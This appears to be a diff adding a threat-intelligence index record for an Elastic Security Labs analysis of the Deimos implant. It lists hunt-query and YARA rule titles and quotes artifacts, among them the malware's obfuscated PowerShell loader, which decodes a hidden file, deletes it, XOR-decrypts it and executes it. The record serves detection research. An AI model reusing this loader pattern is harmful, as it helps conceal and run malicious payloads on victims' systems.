@@ -1,0 +1,54 @@
+{
+ "id": "2022-06-08-elastic-labs-going-coast-to-coast-climbing-the-pyramid-with-the-deimos",
+ "source": "elastic-labs",
+ "sourceName": "Elastic Security Labs",
+ "title": "Going Coast to Coast - Climbing the Pyramid with the Deimos Implant",
+ "url": "https://www.elastic.co/security-labs/threat-command/going-coast-to-coast-climbing-the-pyramid-with-the-deimos-implant",
+ "published": "2022-06-08",
+ "summary": "The Deimos implant was first reported in 2020 and has been in active development; employing advanced analysis countermeasures to frustrate analysis. This post details the campaign TTPs through the malware indicators.",
+ "techniques": [],
+ "cves": [],
+ "queries": [
+  {
+   "language": "EQL",
+   "title": "This query will identify the initial dropped file containing the obfuscated installer",
+   "tables": []
+  },
+  {
+   "language": "EQL",
+   "title": "Figure 16: Hunt query identifying initial installer",
+   "tables": []
+  },
+  {
+   "language": "EQL",
+   "title": "This query will identify any files with a file extension of ten or more characters in the AppData\\Roaming path",
+   "tables": []
+  },
+  {
+   "language": "EQL",
+   "title": "This query will identify a long string value containing the word \"powershell\" in the Registry",
+   "tables": []
+  },
+  {
+   "language": "YARA",
+   "title": "We have created a YARA rule to identify the presence of the Deimos trojan DLL file described in this post",
+   "tables": []
+  }
+ ],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "\"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" -command \"$650326ac2b1100c4508b8a700b658ad7='C:\\Users\\user1\\d2e227be5d58955a8d12db18fca5d787\\a5fb52fc397f782c691961d23cf5e785\\4284a9859ab2184b017070368b4a73cd\\89555a8780abdb39d3f1761918c40505\\83e4d9dd7a7735a516696a49efcc2269\\d1c086bb3efeb05d8098a20b80fc3c1a\\650326ac2b1100c4508b8a700b658ad7';$1e3dadee7a4b45213f674cb23b07d4b0='hYaAOxeocQMPVtECUZFJwGHzKnmqITrlyuNiDRkpgdWbSsfjvLBX';$d6ffa847bb31b563e9b7b08aad22d447=[System.Convert]::FromBase64String([System.IO.File]::ReadAllText($650326ac2b1100c4508b8a700b658ad7));remove-item $650326ac2b1100c4508b8a700b658ad7;for($i=0;$i -lt $d6ffa847bb31b563e9b7b08aad22d447.count;)\\{for($j=0;$j -lt $1e3dadee7a4b45213f674cb23b07d4b0.length;$j++)\\{$d6ffa847bb31b563e9b7b08aad22d447[$i]=$d6ffa847bb31b563e9b7b08aad22d447[$i] -bxor $1e3dadee7a4b45213f674cb23b07d4b0[$j];$i++;if($i -ge $d6ffa847bb31b563e9b7b08aad22d447.count)\\{$j=$1e3dadee7a4b45213f674cb23b07d4b0.length\\}\\}\\};$d6ffa847bb31b563e9b7b08aad22d447=[System.Text.Encoding]::UTF8.GetString($d6ffa847bb31b563e9b7b08aad22d447);iex $d6ffa847bb31b563e9b7b08aad22d447;\"",
+   "program": "powershell.exe",
+   "section": "Details"
+  },
+  {
+   "kind": "command",
+   "platform": "linux",
+   "raw": "base64 -D -i 650326ac2b1100c4508b8a700b658ad7.encoded \\",
+   "program": "base64",
+   "section": "Details"
+  }
+ ]
+}
